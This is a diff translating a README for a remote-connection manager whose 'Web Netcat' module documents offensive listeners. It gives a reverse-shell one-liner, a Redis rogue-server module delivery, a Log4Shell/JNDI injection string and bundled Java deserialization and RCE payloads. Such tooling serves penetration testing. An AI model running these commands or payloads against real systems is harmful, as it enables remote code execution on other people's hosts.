+  - The match window is 4 KB by default and **matches across TCP fragments** (e.g. `exp.` first and `so` later); the window is cleared after a hit so the same bytes do not trigger twice, while new data can match again;
+  - Payload sources: `text`, `base64`, `file` (a file under `data/netcat-payloads/`, such as `exp.so`, `Exploit.class`, `gadget.jar`);
+  - Send wrapping: as-is, or `bulk` (Redis protocol `$<len>\r\n...\r\n`, used to deliver modules / RDB);
+  - Per-connection hit limit, delay before sending after a hit, and whether to close after sending are all configurable per rule;
+  - Every hit and push is recorded on the "events" tab (time, source IP, matched rule, bytes sent).
+- **Built-in service responses** (protocol-level answers layered on top of the rules, both can be active at once):
 
-| 模式 | 内置行为 |
+| Mode | Built-in behaviour |
 | --- | --- |
-| `shell` | 反弹 shell 终端：浏览器交互 + 自动命令集 |
-| `raw` | 只发 banner、按规则应答，适合蜜罐 / 通用端口 |
-| `redis` | Rogue Server：`PING → +PONG`、`REPLCONF/AUTH/SELECT/... → +OK`、`INFO` 返回伪造信息、`PSYNC → +FULLRESYNC` 并下发默认 payload；配合规则（特征 `exp.so` / `PSYNC`，包装 `bulk`）即可完成 `exp.so` 模块投递 |
-| `ldap` | 最小可用 LDAPv3：`BindRequest → success`，`SearchRequest → SearchResultEntry`（`javaClassName` / `javaFactory` / `javaCodeBase` / `javaReferenceAddress` / `javaSerializedData`）+ `SearchResultDone`；也可配置 Referral（`resultCode 10`）让客户端改连其它 LDAP/RMI |
-| `rmi` | 回 `JRMI` 协议头，收到客户端数据后发送配置的原始载荷（base64 或文件），适合投递序列化 gadget |
-| `http` | JNDI CodeBase 服务：按请求路径返回 `data/netcat-payloads/` 里的文件（`.class` 自动 `application/java-vm`、`.jar` 为 `application/java-archive`），未命中时返回配置的固定响应 |
+| `shell` | reverse-shell terminal: browser interaction + auto command set |
+| `raw` | send a banner only, answer by rules — good for honeypots / generic ports |
+| `redis` | Rogue server: `PING → +PONG`, `REPLCONF/AUTH/SELECT/... → +OK`, `INFO` returns faked information, `PSYNC → +FULLRESYNC` plus the default payload; together with rules (signature `exp.so` / `PSYNC`, wrapping `bulk`) this delivers the `exp.so` module |
+| `ldap` | a minimal LDAPv3: `BindRequest → success`, `SearchRequest → SearchResultEntry` (`javaClassName` / `javaFactory` / `javaCodeBase` / `javaReferenceAddress` / `javaSerializedData`) + `SearchResultDone`; a Referral (`resultCode 10`) can also be configured so the client reconnects to another LDAP/RMI |
+| `rmi` | replies with the `JRMI` protocol header, then sends the configured raw payload (base64 or file) once the client talks — good for delivering serialized gadgets |
+| `http` | JNDI CodeBase service: serves files from `data/netcat-payloads/` by request path (`.class` as `application/java-vm`, `.jar` as `application/java-archive`), with a configured fixed response when nothing matches |
 
-- **Payload 文件管理**：界面右上「Payload 文件」可上传 / 删除二进制载荷，规则与服务应答按文件名引用，不用重启。
-- **典型用法**：
+- **Payload file management**: "payload files" at the top-right of the page lets you upload / delete binary payloads; rules and service responses reference them by filename, no restart needed.
+- **Typical usage**:
 
 ```bash
-# 1) 反弹 shell：监听 8888（shell 模式），目标机执行
-bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
+# 1) Reverse shell: listen on 8888 (shell mode), run on the target
+bash -c 'bash -i >& /dev/tcp/<server-ip>/8888 0>&1'
 
-# 2) Redis Rogue：监听 6379（redis 模式），规则「exp.so 请求」→ 文件 exp.so，包装 bulk
-#    受害机 redis-cli 执行 SLAVEOF <服务端IP> 6379 后，模块即被写入其工作目录
+# 2) Redis Rogue: listen on 6379 (redis mode), rule "exp.so request" → file exp.so, wrapped bulk
+#    after the victim runs redis-cli SLAVEOF <server-ip> 6379, the module lands in its working directory
 
-# 3) Log4Shell / JNDI：
-#    - ldap 监听 1389：javaCodeBase=http://<服务端IP>:8081/
-#    - http 监听 8081：serve_payload_dir=true，上传 Exploit.class
-#    - 触发点注入 ${jndi:ldap://<服务端IP>:1389/Exploit}
+# 3) Log4Shell / JNDI:
+#    - ldap listener 1389: javaCodeBase=http://<server-ip>:8081/
+#    - http listener 8081: serve_payload_dir=true, upload Exploit.class
+#    - inject ${jndi:ldap://<server-ip>:1389/Exploit} at the trigger point
 ```
 
-#### 监听配置字段（`data/netcat.json`）
+#### Listener configuration fields (`data/netcat.json`)
 
-界面能配的东西都能直接改 JSON（改完刷新页面生效；运行中的监听会按新配置重启）：
+Everything the UI can configure can also be edited directly in the JSON (refresh the page after editing; running listeners restart with the new config):
 
 ```json
 {
   "listeners": [
     {
-      "name": "Redis Rogue（6379）",
+      "name": "Redis Rogue (6379)",
       "bind": "0.0.0.0",
       "port": 6379,
       "mode": "redis",
       "auto_start": true,
       "rules": [
-        { "name": "exp.so 请求", "enabled": true, "match_type": "contains",
+        { "name": "exp.so request", "enabled": true, "match_type": "contains",
           "pattern": "exp.so", "payload_type": "file", "payload_file": "exp.so",
           "wrap": "bulk", "delay_ms": 50, "close_after": true },
-        { "name": "PSYNC 复制同步", "enabled": true, "match_type": "contains",
+        { "name": "PSYNC replication", "enabled": true, "match_type": "contains",
           "pattern": "PSYNC", "payload_type": "file", "payload_file": "exp.so", "wrap": "bulk" },
-        { "name": "HELLO 探测", "enabled": true, "match_type": "hex",
+        { "name": "HELLO probe", "enabled": true, "match_type": "hex",
           "pattern": "48 45 4c 4c 4f", "payload_type": "text", "payload": "+PONG\r\n" }
       ]
     }
@@ -199,208 +200,208 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 }
 ```
 
-监听（`listeners[]`）字段：
+Listener (`listeners[]`) fields:
 
-| 字段 | 说明 |
+| Field | Description |
 | --- | --- |
-| `id` / `name` | 唯一 ID（自动生成）/ 显示名 |
-| `bind` / `port` | 绑定地址（默认 `0.0.0.0`）/ 端口，1-65535，同一端口只能有一个监听 |
+| `id` / `name` | unique ID (generated) / display name |
+| `bind` / `port` | bind address (default `0.0.0.0`) / port, 1-65535, only one listener per port |
 | `mode` | `shell` / `raw` / `redis` / `ldap` / `rmi` / `http` |
-| `auto_start` | 服务启动时自动监听（含容器重启） |
-| `banner` | 连接建立后立即发送的内容，支持 `\n` 转义 |
-| `auto_cmds` | 仅 `shell`：`cmd`、`delay_ms`、`wait_for`（正则，等输出命中再发）、`max_wait_ms`（默认 10 s） |
-| `rules` | 规则数组，见下表；一个监听可挂任意多条，命中互不影响 |
-| `max_conns` / `initial_delay_ms` | 并发连接上限 / 首次发送前延迟 |
-| `java_code_base` / `java_class_name` / `java_factory` | `ldap`：返回给客户端的 CodeBase 与类名，CodeBase 形如 `http://<IP>:<端口>/` |
-| `jndi_ref_address` / `java_serialized_payload` / `ldap_referral` | `ldap`：`javaReferenceAddress` / `javaSerializedData`（base64）/ 非空则返回 Referral（resultCode 10） |
-| `payload` / `payload_file` | `rmi`：收到客户端数据后发送的 base64 载荷或 payload 文件名（文件优先） |
-| `http_status` / `http_content_type` / `http_body` / `serve_payload_dir` | `http`：固定响应，以及是否按请求路径从 payload 目录取文件 |
+| `auto_start` | start listening automatically when the service starts (container restarts included) |
+| `banner` | content sent immediately after a connection is established, `\n` escapes supported |
+| `auto_cmds` | `shell` only: `cmd`, `delay_ms`, `wait_for` (regex, wait for output to match before sending), `max_wait_ms` (10 s default) |
+| `rules` | array of rules, see below; any number per listener, hits are independent |
+| `max_conns` / `initial_delay_ms` | concurrent connection limit / delay before the first send |
+| `java_code_base` / `java_class_name` / `java_factory` | `ldap`: CodeBase and class name returned to the client, CodeBase looks like `http://<ip>:<port>/` |
+| `jndi_ref_address` / `java_serialized_payload` / `ldap_referral` | `ldap`: `javaReferenceAddress` / `javaSerializedData` (base64) / when non-empty a Referral is returned (resultCode 10) |
+| `payload` / `payload_file` | `rmi`: base64 payload or payload filename sent after the client talks (file wins) |
+| `http_status` / `http_content_type` / `http_body` / `serve_payload_dir` | `http`: fixed response, and whether to serve files from the payload directory by request path |
 
-规则（`rules[]`）字段：
+Rule (`rules[]`) fields:
 
-| 字段 | 说明 |
+| Field | Description |
 | --- | --- |
-| `enabled` | 关掉即不参与匹配，配置保留 |
-| `match_type` | `contains`（默认）/ `prefix` / `suffix` / `regex` / `hex` |
-| `pattern` | 特征；`hex` 用空格分隔十六进制字节，如 `00 01 02` |
-| `ignore_case` | 大小写不敏感（对 `contains` / `prefix` / `suffix` / `regex` 生效） |
-| `window` | 参与匹配的滚动窗口字节数，默认 4096；跨 TCP 分片也能命中 |
-| `payload_type` / `payload` / `payload_file` | `text` / `base64` / `file`（文件在 `data/netcat-payloads/`） |
-| `wrap` | 空=原样发送；`bulk`=Redis 批量字符串 `$<len>\r\n<payload>\r\n` |
-| `send_times` | 每条连接最多命中几次，`0`=不限 |
-| `delay_ms` | 命中后延迟多少毫秒再发 |
-| `close_after` | 发送完成后主动断开该连接 |
+| `enabled` | disable it and it no longer matches, the config is kept |
+| `match_type` | `contains` (default) / `prefix` / `suffix` / `regex` / `hex` |
+| `pattern` | the signature; for `hex`, space-separated hex bytes such as `00 01 02` |
+| `ignore_case` | case-insensitive (applies to `contains` / `prefix` / `suffix` / `regex`) |
+| `window` | rolling window size in bytes for matching, 4096 by default; matches across TCP fragments |
+| `payload_type` / `payload` / `payload_file` | `text` / `base64` / `file` (files live in `data/netcat-payloads/`) |
+| `wrap` | empty = send as-is; `bulk` = Redis bulk string `$<len>\r\n<payload>\r\n` |
+| `send_times` | how many times a rule may hit per connection, `0` = unlimited |
+| `delay_ms` | milliseconds to wait after a hit before sending |
+| `close_after` | close the connection after sending |
 
-> 一个监听同时挂「`exp.so` 请求」和「`PSYNC`」两条规则，就是 Redis Rogue 投递模块的标准配法；再加一条 `hex` 规则即可兼容二进制协议探测。
+> Attaching both an "`exp.so` request" and a "`PSYNC`" rule to one listener is the standard way to deliver a module through Redis Rogue; adding a `hex` rule also covers binary protocol probing.
 
-#### 内置 Exp Payload（`payloads/`）
+#### Built-in Exp payloads (`payloads/`)
 
-仓库自带一组可直接用的 exp 载荷，启动时自动复制到 `data/netcat-payloads/`（同名文件已存在则保留，不覆盖你上传的），规则 / LDAP / RMI 直接按文件名引用即可：
+The repository ships a set of ready-to-use exp payloads; they are copied to `data/netcat-payloads/` at startup (existing files are kept, so your uploads are never overwritten), and rules / LDAP / RMI can reference them by filename:
 
-| 文件 | 用途 |
+| File | Purpose |
 | --- | --- |
-| `exp.so` | Redis Rogue 模块（x86-64 ELF，`MODULE LOAD ./exp.so` 后可用 `shell.exec "命令"`），随附 `exp.c.example` / `exp.so-README.md` |
-| `Exploit.class` | JNDI 远程类（Log4Shell 等 LDAP/RMI 注入，CodeBase 直接下载执行） |
-| `JNDIObject.class` / `FileDownloader.class` | LDAP Reference 的 ObjectFactory / 远程下载类 |
-| `spark-rce.jar` / `yaml-rce.jar` | CodeBase 指向 jar 的场景（`javaCodeBase=.../jar` + `javaClassName`） |
-| `cc1` / `cc6` / `cc9` / `cb1` | Java 反序列化 gadget（CommonsCollections / CommonsBeanutils），用于 RMI 模式直接发送 |
-| `JRMPClient2_LdapUrl` | JRMPClient 载荷（让目标回连指定 LDAP） |
+| `exp.so` | Redis Rogue module (x86-64 ELF; after `MODULE LOAD ./exp.so` you can use `shell.exec "command"`), shipped with `exp.c.example` / `exp.so-README.md` |
+| `Exploit.class` | JNDI remote class (Log4Shell and other LDAP/RMI injections, downloaded and executed straight from the CodeBase) |
+| `JNDIObject.class` / `FileDownloader.class` | ObjectFactory / remote downloader classes for LDAP References |
+| `spark-rce.jar` / `yaml-rce.jar` | scenarios where the CodeBase points at a jar (`javaCodeBase=.../jar` + `javaClassName`) |
+| `cc1` / `cc6` / `cc9` / `cb1` | Java deserialization gadgets (CommonsCollections / CommonsBeanutils), sent directly in RMI mode |
+| `JRMPClient2_LdapUrl` | JRMPClient payload (makes the target call back to a chosen LDAP) |
 
-种子监听（首次启动生成；redis / ldap / http / rmi 默认自启，反弹 shell 需手动启动）：
+Seed listeners (created on first start; redis / ldap / http / rmi start automatically, the reverse shell must be started manually):
 
-| 端口 | 模式 | 已配置内容 |
+| Port | Mode | Preconfigured |
 | --- | --- | --- |
-| 8888 | shell | 自动下发 `id` / `uname -a` / `pwd`，浏览器终端接管 |
-| 6379 | redis | Rogue 应答 + 两条规则（`exp.so` 请求、`PSYNC`）→ 文件 `exp.so`、`bulk` 包装 |
-| 1389 | ldap | JNDI Reference：`javaClassName/javaFactory=Exploit`，`javaCodeBase=http://$NETCAT_PUBLIC_HOST:8090/` |
-| 8090 | http | JNDI CodeBase 文件服务（`/Exploit.class`、`/exp.so` 按路径返回） |
-| 1099 | rmi | 回 `JRMI` 头后发送 `cc6` 序列化载荷（换成别的文件即换 gadget） |
+| 8888 | shell | auto-sends `id` / `uname -a` / `pwd`, browser terminal takes over |
+| 6379 | redis | Rogue responses + two rules (`exp.so` request, `PSYNC`) → file `exp.so`, `bulk` wrapping |
+| 1389 | ldap | JNDI Reference: `javaClassName/javaFactory=Exploit`, `javaCodeBase=http://$NETCAT_PUBLIC_HOST:8090/` |
+| 8090 | http | JNDI CodeBase file service (`/Exploit.class`, `/exp.so` served by path) |
+| 1099 | rmi | replies with the `JRMI` header then sends the `cc6` serialized payload (point it at another file to change the gadget) |
 
-- `NETCAT_PUBLIC_HOST`：生成 LDAP 的 `javaCodeBase` 用的对外主机，默认 `127.0.0.1`；容器/局域网打靶时在 `.env` 或环境里设成目标机能访问到的本机 IP，例如 `NETCAT_PUBLIC_HOST=192.168.0.123`。
-- Docker 部署已映射 `8888 / 6379 / 1389 / 8090 / 1099` 与 `9000-9010`，换端口时同步改 `docker-compose.yml`。
+- `NETCAT_PUBLIC_HOST`: the externally visible host used to build the LDAP `javaCodeBase`, `127.0.0.1` by default; when attacking from a container or LAN, set it in `.env` or the environment to a local IP the target can reach, e.g. `NETCAT_PUBLIC_HOST=192.168.0.123`.
+- The Docker deployment already maps `8888 / 6379 / 1389 / 8090 / 1099` and `9000-9010`; change `docker-compose.yml` together if you change ports.
 
-> 监听端口是**对外开放的服务**：只在需要的网络环境里启停，用完即停；不要在没有防护的情况下把 shell / LDAP / Redis 监听暴露到公网。所有接入会话都能被任何打开本页面的人接管，请自行加访问控制（反向代理鉴权、VPN、安全组）。
+> Listener ports are **services exposed to the network**: start and stop them only in the environment you need, and stop them when you are done. Do not expose shell / LDAP / Redis listeners to the public internet without protection. Any incoming session can be taken over by anyone who opens this page, so add access control yourself (reverse-proxy auth, VPN, security groups).
 
 ### VNC / RDP / Telnet
 
-- VNC 走 WebSocket 裸转发到 noVNC 客户端；服务器需要密码时自动使用配置里保存的密码。
-- **VNC 画质调节**：连接配置里的「画质」提供 高清 / 均衡 / 流畅 三档，分别映射 noVNC 的 `qualityLevel` 与 `compressionLevel`（9/3、6/6、3/9），画面不缩放，只调整颜色精度与压缩强度，卡顿时选「流畅」。
-- RDP / Telnet 由后端完成 Guacamole 握手（`select → args → size/image/video/audio/timezone → connect → ready`），前端只负责渲染与输入，`guacd` 由 compose 里的独立服务提供。
-- **RDP 画质可调**：连接配置里的「画质」对应 RDP 色深，可选 24 位（高清）、16 位（推荐，省带宽）、8 位（极速）。分辨率不变，只降低颜色精度，带宽和卡顿随之下降；改完需重连生效。
-- **优先有损编码**：握手时按 `image/webp → image/jpeg → image/png` 声明支持的格式，避免大块画面走 PNG 无损编码；同时设置 `force-lossless=false`。
-- **RDP 文件传输**：开启共享盘（`drive-name=rcm`），会话工具栏出现「⇪」上传按钮，选中的文件会出现在远端的共享盘中——Windows 为 `\\tsclient\rcm`，xrdp 为 `~/thinclient_drives/rcm`。
-- **共享盘下载**：RDP 会话工具栏点「🖴」打开「共享盘」面板，可浏览目录、下载文件（支持断点续传），文件也能直接拖到桌面或本地文件夹，或用「同步到本地」把当前目录整个写入本地文件夹。共享盘落地在 guacd 的 `drive-path`（默认 `/tmp/rcm-drive`），Docker 部署时与主程序共用宿主机 `./data/rdp-drive`；远端往共享盘写入文件后，点「刷新」即可看到并下载。guacd 若下发 Guacamole `file` / `filesystem` 推送指令，浏览器也会自动弹出下载（`onfile`、`onfilesystem` 均已接）。
-- **双向剪贴板**：本地按 `Cmd+V` / `Ctrl+V` 通过 Guacamole clipboard 流把文本送入远端；远端复制的文本也会写回本地系统剪贴板（非 HTTPS 环境自动降级为 `execCommand`）。
-- **声音**：握手声明 `audio/L16`、`audio/L8`，RDP 会话的声音在浏览器里直接播放（需先点击过会话画面，满足浏览器的自动播放策略）。
-- **Telnet**：新增连接类型，默认端口 23，复用同一套 guacd 通道；配色、字号、`xterm-256color` 终端类型均已调好。Telnet 是明文协议，只建议在内网或隧道内使用。
+- VNC is forwarded raw over WebSocket to the noVNC client; when the server requires a password the one saved in the config is used automatically.
+- **VNC quality control**: the "quality" setting in the connection offers high / balanced / smooth, mapping to noVNC's `qualityLevel` and `compressionLevel` (9/3, 6/6, 3/9). The picture is not scaled — only color precision and compression strength change; pick "smooth" when it stutters.
+- RDP / Telnet complete the Guacamole handshake in the backend (`select → args → size/image/video/audio/timezone → connect → ready`); the frontend only renders and sends input, and `guacd` is provided by a separate service in compose.
+- **Adjustable RDP quality**: the "quality" setting maps to RDP color depth — 24-bit (high), 16-bit (recommended, saves bandwidth), 8-bit (fastest). Resolution is unchanged and only color precision drops, so bandwidth and stutter decrease; reconnect for the change to take effect.
+- **Lossy encoding preferred**: during the handshake it declares `image/webp → image/jpeg → image/png` in that order, keeping large frames away from lossless PNG, and sets `force-lossless=false`.
+- **RDP file transfer**: with the shared drive enabled (`drive-name=rcm`), an "⇪" upload button appears in the session toolbar and the chosen files show up in the remote shared drive — `\\tsclient\rcm` on Windows, `~/thinclient_drives/rcm` on xrdp.
+- **Shared drive download**: click "🖴" in the RDP session toolbar to open the "shared drive" panel — browse directories, download files (resumable), drag files to the desktop or a local folder, or use "sync to local" to write the whole current directory into a local folder. The shared drive is rooted at guacd's `drive-path` (`/tmp/rcm-drive` by default) and, in the Docker deployment, shares the host's `./data/rdp-drive`; after the remote side writes files there, click "refresh" to see and download them. If guacd issues Guacamole `file` / `filesystem` push instructions, the browser also pops the download automatically (`onfile` and `onfilesystem` are both wired up).
+- **Two-way clipboard**: `Cmd+V` / `Ctrl+V` locally pushes text to the remote through the Guacamole clipboard stream; text copied on the remote side is written back to the local system clipboard (falling back to `execCommand` outside HTTPS).
+- **Audio**: the handshake declares `audio/L16`, `audio/L8`, and RDP session audio plays directly in the browser (after you click the session view once, to satisfy the browser autoplay policy).
+- **Telnet**: a new connection type with port 23 by default, reusing the same guacd channel; colors, font size and the `xterm-256color` terminal type are already tuned. Telnet is plaintext — use it only on an internal network or inside a tunnel.
 
-### 会话窗口
+### Session window
 
-- 缩放（`−` / `⟲` / `+`）、全屏（`⛶`）。
-- **最小化（`↘`）**：把当前窗口等比例动画缩回该连接卡片的位置，连接**不中断**，卡片标记「运行中」；再点卡片即从卡片位置等比放大恢复原会话。
-- **关闭（`✕`）**：先截图并等上传完成，再断开连接，随后自动刷新该卡片的背景图。
+- Zoom (`−` / `⟲` / `+`), fullscreen (`⛶`).
+- **Minimize (`↘`)**: animates the window proportionally back to its card position without **interrupting** the connection, and the card is tagged "running"; clicking the card again scales it back from the card position and restores the same session.
+- **Close (`✕`)**: takes a screenshot, waits for the upload to finish, then disconnects, and finally refreshes that card's background.
 
-| 快捷键 | 作用 |
+| Shortcut | Effect |
 | --- | --- |
-| `Cmd+V` / `Ctrl+V` | 粘贴文本；若剪贴板里是文件且当前为 SSH，则直接上传到远端当前目录 |
-| `Cmd+C`（macOS）/ `Ctrl+Shift+C`（Windows、Linux） | 把终端选区写入系统剪贴板 |
-| `Ctrl+C` | 照常发送 SIGINT，不会被复制逻辑拦截 |
+| `Cmd+V` / `Ctrl+V` | paste text; if the clipboard holds files and the session is SSH, upload them to the remote current directory |
+| `Cmd+C` (macOS) / `Ctrl+Shift+C` (Windows, Linux) | write the terminal selection to the system clipboard |
+| `Ctrl+C` | sends SIGINT as usual, never intercepted by the copy logic |
 
-### 卡片背景图
+### Card backgrounds
 
-- 会话进行中每 2 秒检测一次画面是否变化（降采样指纹比对），有变化时**最短间隔 10 秒**上传一次并替换卡片背景；最小化到后台后仍持续更新。
-- 截图统一降采样为 JPEG，服务端只保留每台连接的最新一张，长时间挂着也不会把磁盘写满。
+- While a session is running the view is checked for changes every 2 seconds (downsampled fingerprint comparison); when it changed, an upload happens at most every **10 seconds** and replaces the card background. Updates continue after minimizing to the background.
+- Screenshots are downsampled to JPEG and the server keeps only the latest one per connection, so running everything for a long time will not fill the disk.
 
-## 特点
+## Highlights
 
-- **零客户端**：浏览器打开就能用，不需要在每台设备上装终端 / 远程桌面软件。
-- **开箱即用**：启动时自动接管 `~/.ssh` 里的密钥，已有免密登录习惯无需改动。
-- **离线可构建**：前端依赖与 Go 依赖都走 `vendor/`，`docker build` 不需要外网。
-- **数据即文件**：JSON + 截图文件，备份就是拷 `data/` 目录，没有数据库依赖。
-- **会话保活**：最小化只是「收进卡片」，SSH/远程桌面会话在后台继续跑，随时点开继续操作。
-- **文件双向传输**：SSH 支持拖拽 / 粘贴上传、面板下载、拖出到桌面与整目录同步；RDP 通过共享盘同样能双向取文件。
-- **剪贴板贯通**：文本可双向同步，终端选区能直接复制到系统剪贴板，粘贴也不需要右键菜单。
-- **单二进制 + 内嵌前端**：`go build` 出一个可执行文件，前端资源打包在二进制内。
+- **Zero client**: open a browser and go — no terminal / remote desktop software on every device.
+- **Works out of the box**: keys from `~/.ssh` are taken over at startup, so your existing passwordless setup needs no changes.
+- **Offline buildable**: frontend and Go dependencies are both vendored, so `docker build` needs no internet.
+- **Data is just files**: JSON plus screenshot files — backup means copying `data/`, no database dependency.
+- **Sessions stay alive**: minimizing only "tucks it into the card"; SSH / remote desktop sessions keep running in the background and can be reopened any time.
+- **Two-way file transfer**: SSH supports drag-and-drop / paste upload, panel download, drag out to the desktop and whole-directory sync; RDP moves files both ways through the shared drive.
+- **Clipboard everywhere**: text syncs both ways, terminal selections copy straight to the system clipboard, and pasting needs no context menu.
+- **Single binary with embedded frontend**: `go build` produces one executable with the frontend packaged inside.
 
-## 技术栈
+## Tech stack
 
-| 层 | 技术 |
+| Layer | Technology |
 | --- | --- |
-| 后端 | Go 1.21+、Gin、gorilla/websocket |
-| SSH | `golang.org/x/crypto/ssh`（密钥/密码认证、PTY、WindowChange、端口转发） |
-| SFTP | `github.com/pkg/sftp`（按需建立独立会话，复用同一套认证） |
-| VNC | WebSocket ↔ TCP 裸转发 + noVNC 1.4 |
-| RDP | Guacamole 协议隧道 + `guacd` 1.5.5 |
-| Telnet | Guacamole 协议隧道 + `guacd` 1.5.5（终端渲染） |
-| 前端 | 原生 JS、xterm.js 5.3（含 canvas 渲染器用于截图）、noVNC、guacamole-common-js |
-| 存储 | JSON 文件（`data/connections.db`）+ 截图文件（`data/screenshots/`） |
-| 部署 | Docker 多阶段构建 + docker compose |
+| Backend | Go 1.21+, Gin, gorilla/websocket |
+| SSH | `golang.org/x/crypto/ssh` (key/password auth, PTY, WindowChange, port forwarding) |
+| SFTP | `github.com/pkg/sftp` (independent on-demand sessions, same authentication) |
+| VNC | WebSocket ↔ TCP raw forwarding + noVNC 1.4 |
+| RDP | Guacamole protocol tunnel + `guacd` 1.5.5 |
+| Telnet | Guacamole protocol tunnel + `guacd` 1.5.5 (terminal rendering) |
+| Frontend | vanilla JS, xterm.js 5.3 (with the canvas renderer used for screenshots), noVNC, guacamole-common-js |
+| Storage | JSON files (`data/connections.db`) + screenshot files (`data/screenshots/`) |
+| Deployment | Docker multi-stage build + docker compose |
 
-## 目录结构
+## Layout
 
 ```
 remote-connect-manager/
-├── main.go                     # 路由、embed 前端、启动时自动导入 ~/.ssh 密钥
+├── main.go                     # routes, embedded frontend, auto-import of ~/.ssh keys at startup
 ├── internal/
-│   ├── config/                 # 连接配置 CRUD（JSON 持久化）
-│   ├── keys/                   # 密钥库：扫描、生成、导入、编辑、加载签名器
-│   ├── ssh/                    # SSH WebSocket + PTY 透传
-│   ├── sftp/                   # SFTP 文件管理 API（列表 / 上传 / 下载 / 建目录 / 删除）
-│   ├── tunnel/                 # SSH 端口转发（正向 ssh -L / 反向 ssh -R）
-│   ├── vnc/                    # VNC WebSocket 裸转发
-│   ├── rdp/                    # RDP / Telnet：guacd 握手与双向透传
-│   ├── rdpdrive/               # RDP 共享盘浏览与下载 API
-│   ├── netcat/                 # Web Netcat：端口监听、规则应答、反弹 shell 终端、LDAP/Redis/RMI/HTTP 应答
-│   ├── screenshot/             # 截图落盘与旧图清理
-│   └── testutil/               # 单元测试用的内存 SSH / SFTP 服务端
+│   ├── config/                 # connection config CRUD (JSON persistence)
+│   ├── keys/                   # key store: scan, generate, import, edit, load signer
+│   ├── ssh/                    # SSH WebSocket + PTY passthrough
+│   ├── sftp/                   # SFTP file API (list / upload / download / mkdir / remove)
+│   ├── tunnel/                 # SSH port forwarding (local ssh -L / remote ssh -R)
+│   ├── vnc/                    # VNC WebSocket raw forwarding
+│   ├── rdp/                    # RDP / Telnet: guacd handshake and bidirectional passthrough
+│   ├── rdpdrive/               # RDP shared drive browse and download API
+│   ├── netcat/                 # Web Netcat: listeners, rule responses, reverse-shell terminal, LDAP/Redis/RMI/HTTP responses
+│   ├── screenshot/             # screenshot persistence and old-image cleanup
+│   └── testutil/               # in-memory SSH / SFTP servers for unit tests
 ├── web/
-│   ├── index.html              # 页面结构
+│   ├── index.html              # page structure
 │   ├── css/style.css
-│   ├── js/app.js               # 卡片、配置弹窗、密钥弹窗、会话与截图逻辑
-│   └── vendor/                 # xterm / noVNC / guacamole 本地化依赖
-├── data/                       # 运行时数据（配置、截图、密钥），首次启动自动创建
-├── payloads/                   # 随镜像发布的内置 Exp 载荷（首次启动复制到 data/netcat-payloads/）
-├── vendor/                     # Go 依赖（离线构建）
-├── .github/workflows/release.yml  # 推 v* 标签自动编译三平台二进制并发布
+│   ├── js/app.js               # cards, config dialog, key dialog, session and screenshot logic
+│   └── vendor/                 # vendored xterm / noVNC / guacamole dependencies
+├── data/                       # runtime data (config, screenshots, keys), created on first start
+├── payloads/                   # built-in Exp payloads shipped with the image (copied to data/netcat-payloads/ on first start)
+├── vendor/                     # Go dependencies (offline build)
+├── .github/workflows/release.yml  # pushing a v* tag builds three platforms and publishes a release
 ├── Dockerfile
 ├── docker-compose.yml
 └── start.sh
 ```
 
-## 编译
+## Building
 
-### 本地编译
+### Local build
 
-需要 Go 1.21+。依赖已随仓库提供（`vendor/`），无需联网：
+Go 1.21+ is required. Dependencies ship with the repository (`vendor/`), so no network is needed:
 
 ```bash
 git clone https://github.com/hktalent/remote-connect-manager.git
 cd remote-connect-manager
 
-# 使用 vendor 离线构建
+# offline build with vendor
 GOFLAGS=-mod=vendor go build -o remote-connect-manager .
 
-# 可选：跑一下
+# optional: run it
 PORT=8080 ./remote-connect-manager
 ```
 
-> 若想更新依赖，可用 `GOFLAGS=-mod=mod GOPROXY=https://goproxy.cn,direct go mod tidy` 后再 `go mod vendor`。
+> To update dependencies, run `GOFLAGS=-mod=mod GOPROXY=https://goproxy.cn,direct go mod tidy` and then `go mod vendor`.
 
-### 跨平台发布（GitHub Actions）
+### Cross-platform release (GitHub Actions)
 
-仓库内置 [.github/workflows/release.yml](.github/workflows/release.yml)：**推送 `v*` 标签即自动编译并发布 Release**，产物是不依赖 Docker 的独立可执行文件。
+The repository includes [.github/workflows/release.yml](.github/workflows/release.yml): **pushing a `v*` tag builds and publishes a release automatically**, producing standalone executables that do not need Docker.
 
 ```bash
 git tag v1.0.0
 git push origin v1.0.0
 ```
 
-工作流会并行编译 5 个目标并上传到 Release：
+The workflow builds five targets in parallel and uploads them to the release:
 
-| 平台 | 架构 | 产物 |
+| Platform | Architecture | Artifact |
 | --- | --- | --- |
-| Linux | amd64 / arm64 | `remote-connect-manager_<版本>_linux_<arch>.tar.gz` |
-| macOS | amd64（Intel）/ arm64（Apple Silicon） | `remote-connect-manager_<版本>_darwin_<arch>.tar.gz` |
-| Windows | amd64 | `remote-connect-manager_<版本>_windows_amd64.zip` |
+| Linux | amd64 / arm64 | `remote-connect-manager_<version>_linux_<arch>.tar.gz` |
+| macOS | amd64 (Intel) / arm64 (Apple Silicon) | `remote-connect-manager_<version>_darwin_<arch>.tar.gz` |
+| Windows | amd64 | `remote-connect-manager_<version>_windows_amd64.zip` |
 
-- 编译参数：`CGO_ENABLED=0`（纯静态、无 C 依赖）、`-trimpath`、`-ldflags "-s -w -X main.version=<标签>"`，前端 `web/` 由 `embed.FS` 打包进二进制。
-- 也可以在 Actions 页面手动触发（`Release → Run workflow`），填一个版本号即可。
-- 需要本地复现某个平台时：
+- Build flags: `CGO_ENABLED=0` (fully static, no C dependencies), `-trimpath`, `-ldflags "-s -w -X main.version=<tag>"`; the `web/` frontend is embedded into the binary via `embed.FS`.
+- You can also trigger it manually from the Actions page (`Release → Run workflow`) with a version number.
+- To reproduce a platform build locally:
 
 ```bash
 GOOS=windows GOARCH=amd64 CGO_ENABLED=0 GOFLAGS=-mod=vendor \
   go build -trimpath -ldflags "-s -w -X main.version=v1.0.0" -o rcm.exe .
 ```
 
-### Docker 构建
+### Docker build
 
 ```bash
 docker build -t remote-connect-manager:latest .
 ```
 
-多阶段构建：`golang` 镜像里离线编译出静态二进制，再拷进 `debian:bookworm-slim`，镜像内只保留可执行文件、`web/`、`payloads/` 与启动脚本。
+Multi-stage build: a static binary is compiled offline in the `golang` image and copied into `debian:bookworm-slim`; the image keeps only the executable, `web/`, `payloads/` and the start script.
 
-#### 打 tag 与推送镜像
+#### Tagging and pushing the image
 
 ```bash
 docker tag remote-connect-manager:latest hktalent/remote-connect-manager:latest
@@ -410,11 +411,11 @@ docker push hktalent/remote-connect-manager:latest
 docker push hktalent/remote-connect-manager:20261118
 ```
 
